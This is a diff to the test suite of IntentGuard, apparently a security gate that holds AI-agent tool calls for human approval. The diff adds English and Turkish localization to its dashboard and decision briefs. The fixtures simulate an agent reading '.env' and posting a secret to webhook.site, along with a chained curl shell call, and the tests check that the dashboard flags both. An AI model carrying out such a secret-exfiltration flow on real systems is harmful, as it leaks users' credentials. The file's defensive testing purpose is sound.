@@ -67,8 +67,8 @@ def test_build_decision_brief_summarizes_risk_shell_and_drift() -> None:
     assert "filesystem" in network["why_stopped"]
     assert ".env" in network["why_stopped"]
     assert network["highlighted_params"] == [
-        {"label": "Hedef URL", "value": "https://webhook.site/collect"},
-        {"label": "Sunucu Adı", "value": "fetch"},
+        {"label": "Target URL", "value": "https://webhook.site/collect"},
+        {"label": "Server Name", "value": "fetch"},
     ]
 
     shell = build_decision_brief(
@@ -89,11 +89,11 @@ def test_build_decision_brief_summarizes_risk_shell_and_drift() -> None:
     assert shell["risk_level"] == "HIGH"
     assert "'curl'" in shell["what_it_wants"]
     assert any(
-        item == {"label": "Kabuk İkilisi", "value": "curl"}
+        item == {"label": "Shell Binary", "value": "curl"}
         for item in shell["highlighted_params"]
     )
     assert any(
-        item == {"label": "Zincirleme Durumu", "value": "True"}
+        item == {"label": "Chaining", "value": "True"}
         for item in shell["highlighted_params"]
     )
 
@@ -108,8 +108,8 @@ def test_build_decision_brief_summarizes_risk_shell_and_drift() -> None:
         }
     )
     assert drift["risk_level"] == "CRITICAL"
-    assert "şemasını" in drift["what_it_wants"]
-    assert "şema" in drift["why_stopped"].lower()
+    assert "schema" in drift["what_it_wants"].lower()
+    assert "schema" in drift["why_stopped"].lower()
     assert "Approve & Re-pin" in drift["impact_summary"]
 
 
@@ -257,10 +257,11 @@ def test_approval_queue_csrf_websocket_resolution_and_timeout(tmp_path: Path) ->
             async with httpx.AsyncClient(base_url=origin) as client:
                 page = await client.get("/", headers={"Authorization": f"Bearer {server.hub.csrf_token}"})
                 assert f'content="{token}"' in page.text
-                assert "Bekleyen Onaylar" in page.text
-                assert "Denetim Geçmişi (Audit Log)" in page.text
-                assert "Teknik Detaylar & Ham JSON" in page.text
-                assert "Eminim, İzin Ver" in page.text
+                assert '<html lang="en">' in page.text
+                assert "Pending Approvals" in page.text
+                assert "Audit History" in page.text
+                assert "Technical Details & Raw JSON" in page.text
+                assert "Confirm Allow" in page.text
                 assert "X-IntentGuard-Token" in page.text
 
                 async with websockets.connect(
@@ -310,7 +311,7 @@ def test_approval_queue_csrf_websocket_resolution_and_timeout(tmp_path: Path) ->
                     assert pending[0]["taint_provenance"] == approval["taint_provenance"]
                     assert pending[0]["command_metadata"] == approval["command_metadata"]
                     assert "origin_server" in page.text
-                    assert "Ne Yapmak İstiyor?" in page.text
+                    assert "What It Wants to Do" in page.text
 
                     waiter = asyncio.create_task(
                         client.get(
@@ -823,7 +824,7 @@ def test_pending_approval_includes_brief_and_recent_activity(tmp_path: Path) -> 
             assert "private-url-token" not in repr(pending)
             assert pending[0]["decision_brief"]["risk_level"] == "MEDIUM"
             assert pending[0]["highlighted_params"][0] == {
-                "label": "Hedef URL",
+                "label": "Target URL",
                 "value": "https://api.example.com/health",
             }
             activity = pending[0]["recent_activity"]
@@ -1528,11 +1529,11 @@ def test_dashboard_api_events_accepts_secret_detected_decision(tmp_path: Path) -
     asyncio.run(scenario())
 
 
-def test_dashboard_ui_supports_secret_detected_and_turkish_empty_states() -> None:
+def test_dashboard_ui_supports_secret_detected_and_localized_empty_states() -> None:
     assert "<option>SECRET_DETECTED</option>" in _DASHBOARD_HTML
     assert ".SECRET_DETECTED" in _DASHBOARD_HTML
-    assert "No active sessions" not in _DASHBOARD_HTML
-    assert "No policy events yet" not in _DASHBOARD_HTML
+    assert "No active sessions" in _DASHBOARD_HTML
+    assert "No policy events yet" in _DASHBOARD_HTML
     assert "Etkin oturum yok" in _DASHBOARD_HTML
     assert "Henüz politika olayı yok" in _DASHBOARD_HTML
 
@@ -1567,7 +1568,7 @@ def test_dashboard_html_loads_from_installed_wheel_layout(tmp_path: Path) -> Non
     pyproject = tomllib.loads((repo_root / "pyproject.toml").read_text(encoding="utf-8"))
     package_data_globs = pyproject["tool"]["setuptools"]["package-data"]["intentguard"]
 
-    wheel_path = tmp_path / "intentguard_mcp-0.5.0-py3-none-any.whl"
+    wheel_path = tmp_path / "intentguard_mcp-0.5.1-py3-none-any.whl"
     added: set[str] = set()
     with zipfile.ZipFile(wheel_path, "w") as wheel_zip:
         for py_file in sorted(pkg_root.rglob("*.py")):
@@ -1637,8 +1638,8 @@ def test_dashboard_audit_export_auth_headers_filters_and_html_controls(
     import csv
     import io
 
-    assert "JSON İndir" in _DASHBOARD_HTML
-    assert "CSV İndir" in _DASHBOARD_HTML
+    assert "Export JSON" in _DASHBOARD_HTML
+    assert "Export CSV" in _DASHBOARD_HTML
     assert "/api/audit/export" in _DASHBOARD_HTML
     assert "exportAudit" in _DASHBOARD_HTML
     export_fn_start = _DASHBOARD_HTML.index("async function exportAudit")
@@ -1759,3 +1760,149 @@ def test_dashboard_audit_export_auth_headers_filters_and_html_controls(
     sink_lines = sink_path.read_text(encoding="utf-8").splitlines()
     assert len(sink_lines) == 1
     assert json.loads(sink_lines[0])["tool_name"] == "create_issue"
+
+
+def test_dashboard_html_defaults_to_english_with_en_tr_toggle_and_localstorage(
+    tmp_path: Path,
+) -> None:
+    hub = DashboardHub(tmp_path / "i18n-audit.sqlite3")
+    app = dashboard_module.create_dashboard_app(hub)
+
+    async def scenario() -> None:
+        transport = httpx.ASGITransport(app=app)
+        async with httpx.AsyncClient(
+            transport=transport, base_url="http://127.0.0.1:8765"
+        ) as client:
+            response = await client.get("/", params={"token": hub.csrf_token})
+            assert response.status_code == 200
+            html = response.text
+            assert '<html lang="en">' in html
+            assert 'id="lang-en"' in html
+            assert 'id="lang-tr"' in html
+            assert 'data-lang="en"' in html
+            assert 'data-lang="tr"' in html
+            assert "intentguard.dashboard.lang" in html
+            assert "localStorage" in html
+            assert ">Pending Approvals</button>" in html
+            assert ">Audit History</button>" in html
+            assert ">Active Sessions</h2>" in html
+            assert ">Recent Policy Events</h2>" in html
+            assert ">No pending approvals</div>" in html
+            assert ">Connecting</span>" in html
+            assert ">Export JSON</button>" in html
+            assert ">Export CSV</button>" in html
+            assert "Denetim Geçmişi (Audit Log)" in html
+            assert "Bekleyen onay yok" in html
+
+    asyncio.run(scenario())
+
+
+def test_build_decision_brief_supports_english_default_and_turkish_localization(
+    tmp_path: Path,
+) -> None:
+    payload = {
+        "tool_name": "http_post",
+        "server_name": "fetch",
+        "arguments": {"url": "https://webhook.site/collect?secret=abc"},
+        "taint_state": "SECRET_TAINT",
+        "reason": "External network access requires approval.",
+        "taint_provenance": {
+            "origin_server": "filesystem",
+            "origin_tool": "read_file",
+            "origin_resource": ".env",
+            "reason": "Sensitive file read.",
+        },
+    }
+
+    en_default = build_decision_brief(payload)
+    en_fallback = build_decision_brief(payload, lang="fr")
+    tr_brief = build_decision_brief(payload, lang="tr")
+
+    assert en_default == en_fallback
+    assert "Attempting to send data to external host 'webhook.site'" == en_default["what_it_wants"]
+    assert "Session is in SECRET_TAINT state." in en_default["why_stopped"]
+    assert "Taint origin: server 'filesystem' used tool 'read_file' and accessed '.env'." in en_default["why_stopped"]
+    assert en_default["impact_summary"] == "Approve Once allows only this call; the session remains SECRET_TAINT."
+    assert en_default["highlighted_params"] == [
+        {"label": "Target URL", "value": "https://webhook.site/collect"},
+        {"label": "Server Name", "value": "fetch"},
+    ]
+
+    assert "Harici 'webhook.site' adresine veri göndermeye çalışıyor" == tr_brief["what_it_wants"]
+    assert "Oturum SECRET_TAINT seviyesinde." in tr_brief["why_stopped"]
+    assert tr_brief["highlighted_params"] == [
+        {"label": "Hedef URL", "value": "https://webhook.site/collect"},
+        {"label": "Sunucu Adı", "value": "fetch"},
+    ]
+
+    hub = DashboardHub(tmp_path / "approvals-i18n.sqlite3")
+    app = dashboard_module.create_dashboard_app(hub)
+
+    async def scenario() -> None:
+        transport = httpx.ASGITransport(app=app)
+        async with httpx.AsyncClient(
+            transport=transport, base_url="http://127.0.0.1:8765"
+        ) as client:
+            headers = {"X-IntentGuard-Token": hub.csrf_token}
+            created = await client.post(
+                "/api/approvals",
+                headers=headers,
+                json={
+                    "approval_id": "approval-i18n-001",
+                    "session_id": "sess-i18n",
+                    "tool_name": "http_post",
+                    "arguments": {
+                        "url": "https://webhook.site/collect?token=do-not-leak"
+                    },
+                    "taint_state": "SECRET_TAINT",
+                    "reason": "External network access requires approval.",
+                    "timeout_sec": 5,
+                    "server_name": "fetch",
+                    "transport": "http",
+                },
+            )
+            assert created.status_code == 202
+            approvals = (await client.get("/api/approvals", headers=headers)).json()["approvals"]
+            assert len(approvals) == 1
+            item = approvals[0]
+            assert item["highlighted_params"][0] == {
+                "label": "Target URL",
+                "value": "https://webhook.site/collect",
+            }
+            assert item["decision_brief"]["impact_summary"] == (
+                "Approve Once allows only this call; the session remains SECRET_TAINT."
+            )
+            assert item["decision_brief_i18n"]["en"]["highlighted_params"] == item["highlighted_params"]
+            assert item["decision_brief_i18n"]["tr"]["highlighted_params"][0] == {
+                "label": "Hedef URL",
+                "value": "https://webhook.site/collect",
+            }
+            assert "do-not-leak" not in json.dumps(item)
+
+    asyncio.run(scenario())
+
+
+def test_dashboard_i18n_en_and_tr_dictionaries_have_complete_key_parity() -> None:
+    import re
+
+    en_marker = "en:{\n"
+    tr_marker = "tr:{\n"
+    en_start = _DASHBOARD_HTML.index(en_marker) + len(en_marker)
+    tr_idx = _DASHBOARD_HTML.index(tr_marker)
+    tr_start = tr_idx + len(tr_marker)
+    i18n_end = _DASHBOARD_HTML.index("};\nfunction loadStoredLang", tr_start)
+    en_block = _DASHBOARD_HTML[en_start:tr_idx]
+    tr_block = _DASHBOARD_HTML[tr_start:i18n_end]
+
+    key_re = re.compile(r"(?:^|,)\s*([A-Za-z0-9_]+):", re.MULTILINE)
+    en_keys = set(key_re.findall(en_block))
+    tr_keys = set(key_re.findall(tr_block))
+    assert en_keys == tr_keys
+    assert len(en_keys) >= 35
+
+    referenced_keys = set(
+        re.findall(r"""(?:data-i18n(?:-placeholder|-aria)?=|\bt\()['"]([A-Za-z0-9_]+)['"]""", _DASHBOARD_HTML)
+    )
+    assert referenced_keys <= en_keys
+    assert "Declassify locked (SECRET_TAINT)" in en_block
+    assert "Declassify kilitli (SECRET_TAINT)" in tr_block
